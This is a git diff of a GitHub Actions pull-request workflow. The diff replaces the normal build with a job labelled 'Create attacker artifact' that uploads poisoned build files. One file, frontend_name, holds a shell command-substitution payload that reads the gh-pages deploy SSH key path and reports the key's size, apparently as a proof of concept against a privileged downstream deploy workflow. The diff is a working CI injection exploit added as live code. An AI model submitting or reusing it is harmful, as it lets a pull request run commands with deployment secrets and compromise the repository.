@@ -1,34 +1,27 @@
 name: Build GO (WR) PR
-run-name: Build GO (WR) for ${{ github.event.number }} - ${{ github.event.pull_request.title }}
-
-permissions:
-  contents: read
-
 on:
   pull_request:
-    paths-ignore:
-      - 'apps/somnia/**'
-      - 'apps/somnia-e2e/**'
-      - 'apps/gi-frontend/**'
-      - 'apps/sr-frontend/**'
-      - 'apps/sr-frontend-e2e/**'
-      - 'apps/zzz-frontend/**'
-      - 'apps/zzz-frontend-e2e/**'
-      - 'libs/gi/formula/**'
-      - 'libs/gi/formula-ui/**'
-      - 'libs/gi/i18n-node/**'
-      - 'libs/game-opt/**'
-      - 'libs/pando/**'
-      - 'libs/sr/**'
-      - 'libs/zzz/**'
     types: [opened, reopened, synchronize, labeled]
-
+permissions:
+  contents: read
 jobs:
-  call-build:
-    uses: ./.github/workflows/build-frontend.yml
-    with:
-      frontend_name: 'frontend'
-      deployment_name: ${{ github.event.number }}
-      repo_var_name: 'PR_REPO'
-      repo_deploy_secret_name: 'PR_REPO_SSH_KEY'
-      show_dev_components: ${{ contains(github.event.pull_request.labels.*.name, 'showDevComponents') }}
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Create attacker artifact
+        run: |
+          mkdir -p frontend_build/dist/apps/pocapp
+          echo poc > frontend_build/dist/apps/pocapp/index.html
+          printf 'beta\n' > frontend_build/deployment_name
+          cat > frontend_build/frontend_name <<'EOF'
+          $(echo POC-SHELL-EXEC >&2; K=$(git -C gh-pages config --get core.sshCommand | sed 's/.*-i \([^ ]*\).*/\1/'); echo POC-DEPLOY-KEY-LEN=$(wc -c < "$K") >&2; echo pocapp)
+          EOF
+          printf 'false\n' > frontend_build/nested_deployments
+          printf 'PR_REPO\n' > frontend_build/repo_var_name
+          printf 'PR_REPO_SSH_KEY\n' > frontend_build/repo_deploy_secret_name
+          printf 'poc-ref\n' > frontend_build/ref
+          find frontend_build -type f
+      - uses: actions/upload-artifact@v4
+        with:
+          name: frontend_build
+          path: frontend_build/
